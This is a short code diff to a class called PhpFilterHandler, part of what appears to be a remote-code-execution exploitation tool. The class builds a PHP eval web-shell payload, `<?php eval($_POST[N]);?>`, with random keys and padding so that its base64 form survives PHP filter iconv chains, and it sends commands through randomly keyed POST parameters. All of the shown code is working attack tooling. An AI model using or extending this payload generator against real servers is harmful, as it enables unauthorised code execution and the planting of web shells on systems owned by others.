@@ -531,7 +531,7 @@ class PhpFilterHandler(BaseRceHandler):
 
     The iconv chain is kept as short as possible::
 
-        <?php eval($_POST[N]);//?>
+        <?php eval($_POST[N]);?>
 
     Exec logic, output markers, and the actual command are all sent
     via POST — two randomly-keyed parameters per request:
@@ -625,7 +625,7 @@ class PhpFilterHandler(BaseRceHandler):
     def _build_eval_chain(self):
         """Build the shortest possible eval iconv chain.
 
-        Tries ``<?php eval($_POST[N]);//?>`` with random keys in
+        Tries ``<?php eval($_POST[N]);?>`` with random keys in
         100-999 and trailing-space padding until a base64-safe
         variant is found.
         """
@@ -636,7 +636,7 @@ class PhpFilterHandler(BaseRceHandler):
             for pad in range(20):
                 sp = ' ' * pad
                 php_code = (
-                    f'<?php eval($_POST[{key}]);{sp}//?>')
+                    f'<?php eval($_POST[{key}]);{sp}?>')
                 b64 = base64.b64encode(
                     php_code.encode()).decode().rstrip('=')
                 if '+' in b64 or '/' in b64:
